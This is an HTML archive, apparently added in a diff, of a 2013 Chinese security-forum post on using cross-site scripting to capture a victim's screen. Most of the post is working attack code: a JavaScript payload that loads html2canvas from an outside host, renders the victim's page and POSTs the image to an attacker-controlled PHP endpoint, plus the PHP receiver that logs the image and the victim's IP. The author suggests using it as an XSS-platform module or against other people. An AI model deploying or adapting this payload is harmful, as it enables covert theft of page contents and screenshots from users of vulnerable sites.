@@ -1,0 +1,212 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>利用XSS截取屏幕截图</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>利用XSS截取屏幕截图</h1>
+
+<div class="meta">
+
+作者：lmy
+
+<br>
+
+发布时间：2013-08-29 21:17:40
+
+<br>
+
+浏览：18747
+
+&nbsp;&nbsp;
+
+评论：150
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">利用XSS截取屏幕截图</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-08-29 21:17:40</span>
+<span class="meta_comments"><a href="articles-24018.html#comments">150</a></span>
+                        <span class="meta_author"><a href="members-profile-5537.html" title="lmy" rel="author" class="article-meta-data"><i class="fa fa-user"></i>lmy</a></span>
+                        <span class="meta_eyes">18747</span>
+                        <span class="meta_thumbs_up">7</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+文章来源：y35u<br>
+<br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<br>
+<font color="#303030"><font face="微软雅黑 ">2个月前，长短短（Sogili）在群里发了一个html2canvas.js&nbsp;&nbsp;并给了一个POC</font></font><br>
+<font color="#303030"><font face="微软雅黑 ">我写了一个完整的js来获得对方的屏幕截图</font></font><br>
+<br>
+<font color="#303030"><font face="微软雅黑 ">看代码</font></font><div id="code0"><pre><code>document.write("&lt;script src=\"http:\/\/xj.hk\/html2canvas.js\"&gt;&lt;\/script&gt;");&nbsp; &nbsp;&lt;br&gt;//调用截屏核心功能js,下载地址:http://xj.hk/html2canvas.js<br>
+ <br>
+window.onload=function(){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;html2canvas(document.body, {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;onrendered: function(canvas) {<br>
+ <br>
+//下面开始把抓取到的屏幕图片代码传输和接收，由于代码非常的长，只能使用post<br>
+xhr=function(){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;var request = false;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(window.XMLHttpRequest){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; request = new XMLHttpRequest();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}else if (window.ActiveXObject){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; try{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;request = new window.ActiveXObject('Microsoft.XMLHTTP');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }catch(e){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+ <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return request;<br>
+}();<br>
+ <br>
+request = function(method,src,argv,content_type){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;xhr.open(method,src,false);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(method=='POST')xhr.setRequestHeader('Content-type',content_type);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;xhr.send(argv);&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//发送POST数据<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return xhr.responseText;<br>
+};<br>
+ <br>
+attack_a = function(){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;var src&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;= "http://xj.hk/jp.php";&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//post接收地址<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;var argv_0&nbsp; &nbsp;&nbsp; &nbsp;= "'&amp;screenshot="+canvas.toDataURL();&nbsp; &nbsp; //post字段名称为screenshot<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;request("POST",src,argv_0,"application/x-www-form-urlencoded");<br>
+};<br>
+ <br>
+attack_a();<br>
+ <br>
+ <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;});<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}</code></pre></div><font color="#303030"><font face="微软雅黑 ">如上图1，我把这个加入到了xssme平台里面（配置如上图），可以作为一个模块使用</font></font><br>
+<br>
+<font color="#303030"><font face="微软雅黑 ">当然，你也可以直接把这个保存为1.js，去x别人</font></font><br>
+<br>
+<br>
+<br>
+<font color="#303030"><font face="微软雅黑 ">下面就说接收端了，很简单，上面的js，把数据发送给了</font></font><br>
+<font color="#303030"><font face="微软雅黑 "><div id="code1"><pre><code>http://xj.hk/jp.php</code></pre></div></font></font><br>
+<br>
+<br>
+<font color="#303030"><font face="微软雅黑 ">我们就做一个jp.php</font></font><br>
+<font color="#303030"><font face="微软雅黑 ">代码如下</font></font><div id="code2"><pre><code>&lt;?php<br>
+$screenshot=$_POST['screenshot'];<br>
+$fp=fopen("xss.txt", "at");<br>
+fputs($fp, "TIME: ".date("Y/m/d H:i:s")."&nbsp;&nbsp;IP: ".$_SERVER['REMOTE_ADDR']."&nbsp;&nbsp;image : ".$screenshot." \n");<br>
+fclose($fp);<br>
+?&gt;</code></pre></div><font color="#303030"><font face="微软雅黑 ">我们看下x到的结果</font></font><br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<br>
+<br>
+<br>
+<font color="#303030"><font face="微软雅黑 ">看到了 很长很长的一段data</font></font><br>
+<br>
+<font color="#303030"><font face="微软雅黑 ">我们把这个data复制，并放入火狐的url中去访问，就能看到被x的人的屏幕截图咯</font></font><br>
+<br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<br>
+<br>
+<br>
+</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/55/37_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5537.html"><span>lmy</span></a><span class="posts">91篇文章</span><span class="posts">845篇回复</span><span class="verify"><img src="/images/certification.png" alt="深圳市计算机安全应急服务中心 安全工程师" title="深圳市计算机安全应急服务中心 安全工程师"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
